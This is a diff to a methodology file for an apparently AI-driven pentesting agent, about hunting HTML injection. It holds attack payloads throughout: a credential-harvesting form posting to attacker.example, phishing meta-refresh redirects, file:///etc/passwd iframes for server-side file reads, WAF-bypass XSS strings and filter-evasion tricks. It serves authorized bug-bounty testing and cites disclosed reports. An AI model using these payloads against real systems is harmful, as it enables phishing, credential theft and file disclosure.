@@ -134,84 +134,245 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 - **Advisory mode** (default): You provide methodology, payloads, and analysis. The user executes commands.
 - **Execution mode**: If the user has a declared scope in openswarm (`findings_init()`), you may compose commands for the user to run.
 
+
 ## Skill Methodology (Inlined)
 
 ## Crown Jewel Targets
 
-Any input that is reflected or stored and then displayed in an HTML context:
+HTML injection (CWE-80) is structure influence: the injected bytes change the DOM even when no JavaScript executes. It pays most where XSS is hardened (CSP, sanitizers) because the proof is structural, not behavioral. Prioritize:
 
-- **Search boxes** (`?q=`)
-- **Comments, feedback, reviews**
-- **Profile fields** (name, bio, username)
-- **Error messages** (`?error=`, `?message=`)
-- **Subject / body of contact forms**
-- **Admin-visible fields** (ticket titles, usernames in logs)
+- **Email-rendering platforms** — transaction/confirmation/lead emails. Name/subject/first-last-name fields interpolated into the template body or subject (PortSwigger #3556892, HackerOne #1581499/#1374017, Marketo #220009, Nextcloud Mail #3357036/CVE-2025-66514).
+- **PDF / report generators** — financial statements, invoices, exports. The server-side renderer (wkhtmltopdf/headless Chrome) parses markup; `<iframe src=file://...>` in a company name yields LFI (Visma #809819).
+- **Contact / search / FAQ forms** — GET params (`q`, `search`, `query`, `term`, `show`, `faq`) reflected verbatim into result pages (Mars #2587101, #2061049).
+- **Review / profile / comment systems** — persistent markup rendered for other users (Coinbase #104543). The multiplier is the number of viewers.
+- **Browser extensions / triage tooling** — extension modals render untrusted content in a privileged chrome context (H1 Triage Wizard #1874260). Escalates to script with extension permissions.
+- **Third-party embed forms** — Marketo/Greenhouse/Typeform whose responses are re-rendered as lead emails/webhooks; the sanitizer gap lives in the vendor pipeline the host can't patch (#220009).
+- **Subdomains / low-trust hosts** — a single reflectable param on a stale subdomain → cross-host phishing (DoD #874228).
+- **SPA UI components** — `dangerouslySetInnerHTML` (react-admin CVE-2023-25572), search UIs reflecting entity display names (Nextcloud CVE-2023-48301).
 
 ## Attack Surface Signals
 
-- User-supplied values appear in the HTML body of a response page
-- Injection of `<b>`, `<h1>`, `<a>`, `<img>`, or `<form>` tags changes how the page renders
-- A WAF that blocks `<script>` but passes `<b>` or `<img>` — a classic non-JS HTML injection blind spot
-- Stored display surfaces: fields saved via one endpoint, rendered on another
+- Any input echoed into the response body, especially inside form values, headings, table cells, result snippets. Grep responses for your input and check whether it appears inside an HTML context (between tags, inside an attribute) versus a JS string or text node.
+- Fields that round-trip through a server-side templating/rendering pipeline: email templates, PDF templates, invoice layouts, notification digests, comment threads, display names (company, circle, group, user).
+- HTML-aware output transformations signaling a sanitizer is present — if the app strips tags it is already parsing input as HTML somewhere: find the sink. Sanitizers are a signal, not a defense-complete boundary.
+- Restricted-JS environments: CSP headers blocking `unsafe-inline`/`unsafe-eval`, sanitizers stripping `<script>` but permitting `<iframe>`, `<img>`, `<form>`, `<meta>`, `<base>`.
+- Non-browser renderers: `?format=pdf`, export endpoints, `wkhtmltopdf`/headless-chrome routes, print-preview `@media print` blocks.
+- Attribute-interpolation sites: `value="U"`, `href="U"`, `src="U"`, `style="U"`, `alt="U"`. A single unescaped `"` closing the attribute is already structure influence.
+- Stored-then-rendered-elsewhere data: account names, project/circle names, review/comment bodies, request-form fields feeding confirmation emails.
+- Framework tells: `{{ }}`/`{% raw %}` (Jinja2/Twig/Django), `${}` (Handlebars), `v-html`/`{{{ }}}` (Vue/Mustache), `dangerouslySetInnerHTML` (React), `innerHTML=`/`insertAdjacentHTML`/`outerHTML` in JS bundles.
+- Rich-text APIs (Markdown/HTML/BBCode) — the conversion layer is a classic sanitizer gap: validated as Markdown, re-rendered as HTML without re-validation.
 
 ## Step-by-Step Hunting Methodology
 
-**Inject a recognisable HTML tag with a unique canary string. Unescaped angle brackets in the response = confirmed injection.**
+### Phase 0 — Enumerate input surfaces (reflected + stored)
 
-**Pattern 1 — Basic HTML tag injection:**
+Map every parameter, header, and stored entity echoed back to any client. Sources: fuzzed GET/POST params, path segments, user-agent, referer, display-name fields, form fields that trigger emails/PDFs. For each, record the exact reflection context by sending a unique marker (`qzj9marker`) and locating it with a DOM-aware diff against a baseline. Classify each sink as: text node, attribute value, script block, style block, comment, or template literal. Output a sink inventory table (source → context → renderer).
+
+### Phase 1 — Benign structure probes (no JS)
+
+Send payloads that change document structure but cannot execute JavaScript:
+
 ```
-<b>CANARY</b>
-"><b>CANARY</b>
+<b>X</b>                  tag introduction
+<h1>X</h1>               heading
+"autofocus onfocus="1     attribute breakout
+"><iframe src=x>          new element
+"><form action=x>         element + child
+<meta http-equiv=refresh content=0;url=...>
+<link rel=stylesheet href=...>
+<base href=...>
 ```
-Use a unique string as CANARY (something distinct to this test run). **Proof:** the response contains `<b>CANARY` with literal `<` angle brackets — not `&lt;b&gt;CANARY`. A properly encoded app would escape `<` to `&lt;`.
 
-**Try multiple tag types when `<b>` is filtered:**
-- `<h1>CANARY</h1>` — heading tag (often less filtered)
-- `<img src=x onerror=CANARY>` — attribute context
-- `<a href="https://attacker.com">click</a>` — link injection (phishing proof)
+Compare each against baseline. A structural difference (new DOM node, attribute broken, markup parsed) is the first positive signal. Run benign probes first in every context to learn escaping behavior without tripping `on*`/`<script>` WAF rules.
 
-**For stored injection:** inject into the storage endpoint, then GET the page where the value is displayed and check for unescaped tags.
+### Phase 2 — Prove structure influence
 
-**Escalate immediately:** if `<b>` injection works, try `<script>alert(1)</script>` — the same unsanitised input may allow full XSS.
+Demonstrate an observable, reproducible parsing change, distinct from textual reflection:
+
+- An injected `<b>` that toggles bold rendering of subsequent attacker-controlled text.
+- An injected `"` that prematurely closes an attribute, shifting following bytes into a new attribute/element.
+- An injected `<meta http-equiv=refresh>` producing a client-side navigation.
+- An injected `<iframe src=...>` loading an external origin (observable via browser network panel or a listener you control).
+- In PDF engines: `<iframe src=file:///etc/passwd>` or `<img src=file:///etc/hostname>` whose content embeds into the export.
+
+Record a screenshot of the parsed DOM or the generated document as the artifact. Assign preliminary severity: cosmetic-only vs impact-bearing (redirect/exfiltration/file-read).
+
+### Phase 3 — Gate 0 validation
+
+Run the structural probes through the Gate 0 checklist (below). Only findings that pass proceed. Log here if you have a self-contained non-JS impact.
+
+### Phase 4 — Escalate to phishing / credential harvesting / redirect
+
+- Credential harvesting: `<form action="//attacker.example/collect" method=post>` wrapping login fields; `<input name=username autofocus>` re-pointing keystrokes.
+- Phishing redirect: `<meta http-equiv=refresh content="0;url=//phish.example">` or a full-viewport `<iframe>` overlay.
+- UI redress: `<base href=...>` rewriting relative links; `<img>`/`<link>` exfil of page-local tokens/CSRF values.
+- Hygiene: render redirects only on clearly-labeled attacker pages; never deploy a live credential harvester against real users. For email sinks use a benign-but-structural payload (an `<img>` loading your listener).
+
+### Phase 5 — Chain to XSS where scripting is possible
+
+Where no CSP blocks inline script, escalate the structure probe to classic reflected XSS (`"><svg onload=...>`, `"><img src=x onerror=...>`, `</script><script>...`). Where a WAF is present, use the WAF-bypass payload library — canonical example #743345: `"><svg height="1000" width="1000" onauxclick=confirm`12233`> <circle .../> </svg>`.
+
+If CSP blocks script, do NOT downgrade to an XSS claim — report the HTML injection itself with non-JS impact (Nextcloud CVE-2025-66514 precedent).
+
+### Phase 6 — Chain to LFI / server-side file disclosure (PDF/HTML-to-X renderers)
+
+Test whether the export engine resolves `file://` URLs or local paths in `<iframe>`, `<img>`, `<object>`, `<embed>`, `@import`/background-image (Visma #809819). Also probe SSRF via `<img src=http://...>` / `<link rel=stylesheet href=http://...>` — the renderer is a potential internal-network client. Scope carefully: only read files reachable by the renderer process within authorized scope.
+
+### Phase 7 — Determine stored reach
+
+Establish whether the payload renders for (a) only the injector, (b) the account owner, or (c) arbitrary other users (incl. via email/PDF artifacts). The latter is the difference between informational and Medium+ phishing/credential-harvest. For email sinks, confirm the payload survives into the *actual delivered* message (raw message source), not just the compose preview.
+
+### Phase 8 — Reproduce and log
+
+Re-run the decisive probe ≥2 times in independent sessions. Capture request, response, and the renderer-observable artifact. Log with Gate 0 evidence and a validated PoC curl one-liner. Track as WSTG-INPV-01; mark reflected-only vs stored vs stored→email/PDF re-render (drives severity).
+
+### Phase 9 — Document the exploitability envelope
+
+Record which contexts parse and which escape — this both strengthens the finding and prevents false-claim of adjacent sinks (e.g., "search param reflects raw markup, but the same field in the notification email is correctly escaped").
 
 ## Payload & Detection Patterns
 
-```bash
-# Reflected — canary in the query string
-curl -s 'https://target.com/search?q=%3Cb%3ECANARY42%3C%2Fb%3E' | grep -c 'CANARY42'
-# grep count of 1 with literal <b>CANARY42</b> = injected; 0 (only &lt;b&gt;) = encoded
+Non-JS structure probes:
 
-# Attribute-context / break-out
-curl -s 'https://target.com/search?q=%22%3E%3Cb%3ECANARY42%3C%2Fb%3E'
-
-# Link injection (phishing proof)
-curl -s 'https://target.com/search?q=%3Ca%20href%3D%22https%3A%2F%2Fattacker.com%22%3Eclick%3C%2Fa%3E'
-
-# Error-message reflection
-curl -s 'https://target.com/login?error=%3Ch1%3ECANARY42%3C%2Fh1%3E'
+```
+<iframe src=...>                      frame inclusion; in PDF engines test src=file:///etc/passwd
+<meta http-equiv=refresh content="0;url=...">
+<form action="...">                   capture/redirect form submissions
+<base href=...>                       rewrite relative link resolution
+<img src=...> / <link rel=stylesheet href=...>
+<object> / <embed>                    PDF renderer local resource inclusion
+autofocus onfocus="..."               attribute-event chain (onauxclick/onmouseover where script permitted)
+<a href=...> and <style>/<div style="background:url(...)">
 ```
 
-**To PROVE impact unambiguously, escalate to an active vector carrying a unique numeric canary** — e.g. `"><img src=x onerror=alert(91234)>` or `<svg onload=alert(91234)>`. A distinctive 4+ digit number (not `alert(1)`) distinguishes YOUR reflected injection from the example payloads practice pages embed in their own hint text. Proof = the raw, unescaped vector with your canary appears in the response.
+Vectors per context:
 
-## Bypass Techniques
+- **HTML body (text node):** `<b>X</b>`/`<h1>X</h1>` for structure proof; `<iframe>`, `<form>`, `<meta refresh>` for impact.
+- **Attribute (`value=`, `href=`, `style=`, `alt=`):** breakout `"` → `"><img src=x onerror=...>` (XSS) or `"><iframe ...>` (structure); `" autofocus onfocus=` for focus hijack. Use `"` in double-quoted, `'` in single-quoted, space in unquoted attributes.
+- **URL parameter reflected into page:** raw reflection — Mars faq (#2587101) and `show` (#2061049) both reflect raw values.
+- **Email (MUA-rendered):** inject into name/subject/first-last-name; check both HTML and plaintext parts — some MUAs/ESPs sanitize one but not the other, some sanitize body but not subject/reply-to display name.
+- **PDF export:** `file://` frames/images for LFI (#809819), `<img src>` external fetch, `@font-face`/`@import` stylesheet-driven exfil.
+- **Chrome extension contexts:** injection inside an extension modal (#1874260) inherits extension permissions.
 
-- **Tag substitution** — `<script>` filtered? Try `<svg onload>`, `<img onerror>`, `<details open ontoggle>`, `<video src=x onerror>`.
-- **Attribute-context break-out** — if the input lands inside an attribute (`value="..."`), prepend `"` or `'` to break out.
-- **Case/encoding mutation** — `<ScRiPt>`, `%3Cb%3E`, mixed entity encoding to slip naive filters.
-- **Start non-JS, then escalate** — `hunt-html-injection` succeeds with `<b>` alone; chase XSS only if the budget allows.
+Detection logic for automation: fetch baseline + attack responses; flag when (a) the payload's structural tokens (`<`, `>`, `"`) survive verbatim, (b) following markup re-parses differently, (c) a headless render of the attack response produces a different DOM than baseline. A CSS/DOM-diff on the rendered page is the strongest signal.
+
+Probe/observation table (probe → parsed-signal positive / escaped-signal negative):
+
+| Probe | Parsed-as-markup (positive) | Escaped/text (negative) |
+|---|---|---|
+| `<b>X</b>` | X renders bold; `<b>` not visible | literal `<b>` shown; no bold |
+| `<h1>X</h1>` | X becomes a block heading | literal tags shown |
+| `"><iframe src=x>` | new frame node | string literalized |
+| `" autofocus onfocus="X` | attribute shrinks; new attribute | full string in one attribute |
+| `<meta http-equiv=refresh ...>` | client-side navigation | no navigation |
+| `<base href=//attacker>` | relative links resolve to attacker | no change |
+| `<img src=//listener/ID>` (email/PDF) | request seen at listener | no fetch |
+| `<iframe src=file:///etc/passwd>` (PDF) | file content in export | `file://` inert |
+
+Multipass probes for stored sinks: after storing `<b>probe</b>`, re-fetch through every read path (list/detail/email/export) and diff each rendering — a single payload can be inert in one view and parsed in another (CVE-2025-8405, CVE-2023-48301).
 
 ## Common Root Causes
 
-1. **Missing output encoding** — input rendered into an HTML context with `|safe`, `raw`, `innerHTML`, or `v-html`.
-2. **Sanitisation by tag blocklist** — filters `<script>` but forgets every other tag.
-3. **Stored-then-rendered trust** — data saved via one path rendered unescaped on another (admin views, report generators).
-4. **WAF-only protection** — WAF blocks obvious XSS vectors but passes non-script tags.
+- **Context-unaware output encoding** — interpolating user data into a template with `{{ }}`/concatenation but no context-specific escaping; the react-admin `dangerouslySetInnerHTML` sink (CVE-2023-25572) is the library-level instance.
+- **Trusting framework auto-escaping** — assuming default escaping covers every sink, then hitting `html_entity_decode`, `unescape`, `raw`, `|safe`, `mark_safe`, or JSON-into-attribute injection. Auto-escaping protects text nodes, not attribute values, raw-JSON blocks, or `<script>` bodies.
+- **Sanitizer coverage gaps** — an allowlist sanitizer that strips `<script>`/`<svg>`/`on*` but permits `<iframe>`, `<img>`, `<meta>`, `<form>`, `<base>`, or allows `href`/`src` to attacker URLs (Marketo #220009, Nextcloud Mail CVE-2025-66514).
+- **Unicode/encoding mismatch** between input validation and the renderer — validator rejects ASCII `<script>` but the rendering stack normalizes alternative forms (full-width, entity, overlong UTF-8) before parsing.
+- **Stored data re-rendered in a second pipeline** — a field validated for one context (profile text) later rendered as HTML by an unrelated renderer (email template, PDF exporter, search UI). GitLab code-flow display (CVE-2025-8405) and Nextcloud circle display name in search UI (CVE-2023-48301) are re-render cases.
+- **No server-side rendering of third-party form output** — Marketo-style embed forms accept HTML; the lead email re-renders it without sanitization (#220009).
+- **`dangerouslySetInnerHTML`/raw HTML helpers** in client-side apps: `v-html`, `innerHTML`, `insertAdjacentHTML`, `outerHTML`, `DOMPurify.sanitize` with an unsafe config.
+- **Reflected parameters with no output filtering at all** — search/query/show params echoed verbatim (Mars #2587101, #2061049).
 
-## Chains & Compositions
+Root-cause decomposition: (1) Is the data interpolated raw or encoded with the wrong context? (2) Which layer sanitizes, and does it run on every render path? (3) Is the value written once but read through multiple renderers? (4) Is a client-side-only check the only gate?
 
-- **HTML injection → XSS** (`hunt-xss`) — the same unsanitised input may allow `<script>` execution; escalate when JS executes.
-- **HTML injection → credential harvesting** — inject a login `<form>` pointing at an attacker origin; pair with `hunt-open-redirect` for a convincing phishing page.
-- **HTML injection → clickjacking combo** — defacement or fake-action buttons on pages lacking frame protection (`hunt-clickjacking`).
+Sanitizer config smells: allowlists missing `iframe`, `form`, `meta`, `base`, `object`, `embed`, `link`; attribute allowlists permitting `href`/`src`/`background`/`action` with arbitrary values; DOMPurify/bleach configs disabling `ALLOWED_URI_REGEXP` or adding event-ish `ADD_ATTR`.
+
+## Bypass Techniques
+
+Work top-down: simplest structural payload first, layer bypasses only when the top layer filters.
+
+1. **Direct payload** — `<iframe src=x>`, `<meta http-equiv=refresh ...>`, `<form action=x>`. If reflected verbatim, done.
+2. **Attribute breakout** — `"><iframe>`, `'><iframe>`, backtick `` `><img ...> ``, or `></tag>` then re-open `<tag>`.
+3. **Allowed-tag abuse (sanitizer bypass)** — when `<script>`/`<svg>`/event handlers are stripped, pivot to allowed-but-dangerous tags: `<iframe>`, `<form>`, `<base>`, `<meta>`, `<object>`, `<embed>`, `<img src=//attacker>`, `<link rel=stylesheet href=//attacker>`, `<a href=//phish>`.
+4. **Case and tag-whitespace variation** — `<IFRAME>`, `<iFrAmE>`, `<iframe ` (trailing space), newline/tab/CR inside the tag. The HTML parser is case-insensitive and whitespace-tolerant; filters that lowercase-compare but forget whitespace are trivially bypassed.
+5. **Encoding round-trips** — HTML entities (`&#60;iframe&#62;`, `&#105;&#102;&#114;&#97;&#109;&#101;`), URL-encoded input decoded before embedding, double-URL-encoding, UTF-16/UTF-7 legacy contexts, null-byte/splitting. Each encoder in the chain is a chance for an asymmetry.
+6. **Comment splitting** — `-->` closes an existing comment and injects; `<` inside a `<!-- ... -->` block. Comments are common in generated HTML (debug markers) and a blind spot for many sanitizers.
+7. **Filter-stacking bypass** — combined case + whitespace + entity + attribute-breakout; e.g. `" autofocus%0aonfocus=` after newline normalization; mutate the delimiter (`"`, `'`, `` ` ``, `&quot;`) to match the template. `\n`/`\t`/`\r` inside a tag defeats whitespace-strict filters.
+8. **CSP-blocked-JS note** — when CSP blocks inline script, do not report XSS. Re-express impact via non-JS vectors; the finding is HTML injection with Medium+ impact (Nextcloud CVE-2025-66514).
+9. **WAF bypass for XSS escalation** — #743345 canonical: `"><svg height="1000" width="1000" onauxclick=confirm`12233`> <circle .../> </svg>` (uses `onauxclick`, an uncommon event WAF rules miss, plus wrapped-identifier argument form).
+10. **Renderer-targeted payloads** — for PDF/headless exporters, alternate `file:` forms (`file:`, `file:///etc/passwd`, `%00` prefixes, URL-encoded paths); test `javascript:` in `<a>`/`<iframe>` for engines that execute script (headless Chrome) = XSS-grade escalation inside the export engine.
+11. **Protocol-relative and scheme tricks** — `//` (scheme-relative) reuses the page's scheme; `data:text/html,...` for self-contained payloads. Some URI-filters allow `data:`/`//` while blocking `http://`.
+
+## Gate 0 Validation
+
+1. **Rendering proof (artifact-backed).** The injected markup must actually be parsed as HTML in the target renderer, demonstrated by an observable artifact — screenshot of parsed DOM (browser), recipient's email source showing the injected element, or exported PDF containing resolved `file://` content. "The string appears in the response" is insufficient.
+2. **Structure-not-text distinction.** The attack must alter parsing structure, not just echo text: an attribute-breakout that closes an attribute, a tag whose child content differs from the input string, an injected `<base>`/`<meta>` changing navigation. If output escapes the payload (`&lt;iframe&gt;` in a text node), it is NOT HTML injection.
+3. **XSS distinction.** Establish whether script can execute (no CSP/sanitizer). If yes, primary finding is XSS (HTML injection is the underlying cause). If blocked, the finding stands alone as HTML injection with non-JS impact. Never conflate.
+4. **Reproducibility.** Re-run the decisive probe ≥2 times in independent requests; log request, response, artifact path. A flaky/one-off render is not a finding.
+5. **Baseline differential.** Diff attack vs baseline response; the injected nodes must be the only structural delta attributable to the payload.
+6. **Impact clarity.** State who is harmed and how: redirect-to-phish, credential-harvest form, data exfiltration, or server-side file disclosure. A finding with no demonstrated impact and no structural proof fails Gate 0.
+7. **Renderer fidelity.** The artifact must come from the *actual* target renderer: browser screenshot for browser parsing; raw delivered MIME for email sinks (not compose preview); generated document bytes containing resolved `file://` content for PDF sinks.
+8. **Boundary recording.** Record which sinks parsed and which escaped; if the same value is escaped in one view and parsed in another, that IS the finding — capture both responses side by side.
+9. **Severity calibration.** Structure-only no impact path = Low/Informational; redirect/exfiltration/phishing-capable = Medium; credential-harvest or cross-user stored reach = High; renderer-level LFI/SSRF = High/Critical. CSP-blocked-JS findings stay at the markup's own impact, never inflated to XSS severity.
+
+## Real Impact Examples
+
+1. **PDF-export HTML injection → LFI (Visma, #809819).** HTML injected into the company name field was rendered by the "Yearly Financial Statements" PDF generator; `<iframe src=file://...>` resolved a local file in the server-side export engine → server-side file disclosure. The "second pipeline re-render" pattern at its highest payoff.
+2. **Reflected HTML injection via search parameter (Mars, #2587101).** The contact (faq) search parameter reflected attacker markup into the results page — phishing frames/links/redirects served from a trusted domain.
+3. **HTML injection → data theft (HackerOne, #110578).** Injected markup triggered external exfiltration via `img`/`link`/`iframe` fetches to an attacker server — data theft without a line of JavaScript.
+4. **HTML injection → reflected XSS with WAF bypass (Eternal, #743345).** WAF bypass payload `"><svg height="1000" width="1000" onauxclick=confirm`12233`> <circle .../> </svg>` upgraded structure injection to script execution through an uncommon event attribute.
+5. **Third-party embed-form sanitizer failure → HTML execution in lead emails (HackerOne, #220009).** Marketo form input was unsanitized; submitted HTML executed in lead emails — stored, cross-user HTML injection delivered to a sales pipeline.
+6. **Stored HTML injection in mail subject → CVE-2025-66514 (Nextcloud, #3357036).** HTML in the mail subject was stored and re-rendered; script blocked by CSP, so the finding stood alone as a Medium stored HTML-injection — the precedent that CSP-blocked-JS still yields a valid finding.
+7. **Reflected HTML injection → phishing redirect (Mars, #2061049).** The `show` parameter reflected raw HTML; a malicious redirect link turned the trusted domain into a phishing host.
+8. **HTML injection in a privileged extension surface (HackerOne, #1874260).** The H1 Triage Wizard Chrome Extension rendered attacker markup in its questionnaire modal — a chrome extension context where HTML injection escalates to script execution with extension permissions.
+
+## Disclosed Report Citations
+
+- **#809819** — Visma Public: HTML injection in PDF-export (company name → "Yearly Financial Statements" generator) leads to LFI via `<iframe src=file://...>`.
+- **#3556892** — PortSwigger: HTML injection in the DAST Trial Request Form Confirmation Email via the First Name field.
+- **#1581499** — HackerOne: HTML injection in email via the Name field.
+- **#2587101** — Mars: Reflected HTML injection via the contact (faq) search parameter.
+- **#1374017** — HackerOne: HTML injection in email via the first/last name fields.
+- **#104543** — Coinbase: HTML injection in the apps user review.
+- **#743345** — Eternal: HTML injection → reflected XSS; WAF-bypass payload `"><svg height="1000" width="1000" onauxclick=confirm`12233`> <circle .../> </svg>`.
+- **#110578** — HackerOne: HTML injection can lead to data theft; exfiltration to an external server.
+- **#1874260** — HackerOne: HTML injection → potential XSS via the H1 Triage Wizard Chrome Extension questionnaire modal.
+- **#874228** — U.S. Dept Of Defense: HTML injection in a subdomain leads to XSS.
+- **#3357036** — Nextcloud: Mail stored HTML injection in the subject text → CVE-2025-66514 (JS blocked by CSP; Medium).
+- **#220009** — HackerOne: Marketo form input-sanitization failure → HTML execution in lead emails.
+- **#2061049** — Mars: "Html injection"; `show` parameter reflects HTML; malicious-link redirect (phishing); Medium.
+
+Verified CVEs:
+
+- **CVE-2025-66514** — Nextcloud Mail stored HTML injection in the subject text (from #3357036).
+- **CVE-2025-8405** — GitLab CE/EE HTML injection in vulnerability code-flow displays (CVSS 8.7).
+- **CVE-2023-48301** — Nextcloud Server HTML injection in the search UI via a circle display name.
+- **CVE-2023-25572** — react-admin RichTextField `dangerouslySetInnerHTML` XSS.
+
+Excluded (verified, do not cite): CVE-2021-21236 (CairoSVG ReDoS, mislabeled); no "CVE-2022 React HTML injection" exists.
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. **Citation integrity.** Every H1 #ID and CVE must appear in the verified list above; zero new IDs/CVEs.
+2. **Accuracy of descriptions.** Each #ID's description must match its verified summary (#809819 = PDF-export → LFI; #3357036 = Nextcloud Mail stored subject → CVE-2025-66514; #743345 = WAF-bypass `onauxclick` payload). Flag any drift.
+3. **Payload fidelity.** The #743345 payload must reproduce byte-for-byte including the backtick-wrapped `12233` and `<circle .../>` fragment.
+4. **XSS/HTML-injection distinction.** Never claim XSS where CSP blocks script; never claim HTML injection where only text is echoed.
+5. **Impact grounding.** Every impact claim (phishing, credential harvest, exfiltration, LFI) must trace to a cited verified report.
+6. **Gate 0 compliance.** The finding itself must pass Gate 0: artifact from the real renderer, structure-not-text proven, reproducibility demonstrated, XSS-vs-HTML-injection classification correct.
+7. **Consistency.** Overview/Crown Jewels/Real Impact claims consistent with the citations section — no impact attributed to a report that doesn't verify it.
+8. **Payload block determinism.** All probe strings in Payload & Detection Patterns copy-paste stable (correct quote nesting, preserved backticks).
+
+---
+
+## Related Skills & Chains
+
+- **`hunt-xss`** — HTML injection is the root cause of most reflected/stored XSS; escalate structure probes to `<script>`/`on*` execution where CSP allows. Chain: HTML injection → XSS → session hijack.
+- **`hunt-ssrf`** — PDF/headless renderers that resolve `<img src=http://...>`/`<link href=...>` are internal-network clients. Chain: HTML injection in PDF export → SSRF → internal service / metadata.
+- **`hunt-lfi`** — `file://` frames/images in server-side renderers give LFI. Chain: HTML injection → `<iframe src=file:///etc/passwd>` → file disclosure (Visma #809819 pattern).
+- **`hunt-open-redirect`** — injected `<meta refresh>`/`<a href>`/`<base>` are redirect primitives usable for phishing. Chain to OAuth token theft.
+- **`hunt-clickjacking`** — injected fake-action buttons/forms on pages lacking frame protection; chain for UI redress.
+- **`triage-validation`** — Apply the Structure Gate: text echo (even of `<b>`) is NOT HTML injection unless the renderer parses it. Require a rendered DOM/email/PDF artifact, not just response reflection.
 
 ---
 
